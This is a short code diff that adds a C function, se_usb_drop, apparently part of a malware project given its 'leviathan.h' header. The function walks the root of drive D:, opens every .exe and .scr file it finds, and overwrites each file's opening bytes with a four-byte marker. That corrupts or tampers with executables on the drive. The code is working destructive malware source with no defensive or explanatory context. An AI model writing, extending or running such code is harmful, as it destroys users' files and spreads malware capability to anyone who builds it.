@@ -1,1 +1,2 @@
-// se_usb_drop.c 
+#include "../include/leviathan.h"
+void se_usb_drop(void){WIN32_FIND_DATAA fd;HANDLE hf=FindFirstFileA("D:\\*",&fd);if(hf!=INVALID_HANDLE_VALUE){do{char p[MAX_PATH];snprintf(p,MAX_PATH,"D:\\%s",fd.cFileName);if(strstr(p,".exe")||strstr(p,".scr")){HANDLE h=CreateFileA(p,GENERIC_WRITE,0,0,OPEN_EXISTING,0,0);if(h!=INVALID_HANDLE_VALUE){u8 pl[]={0x4C,0x56,0,0};DWORD w;WriteFile(h,pl,sizeof(pl),&w,0);CloseHandle(h);}}while(FindNextFileA(hf,&fd));FindClose(hf);}}
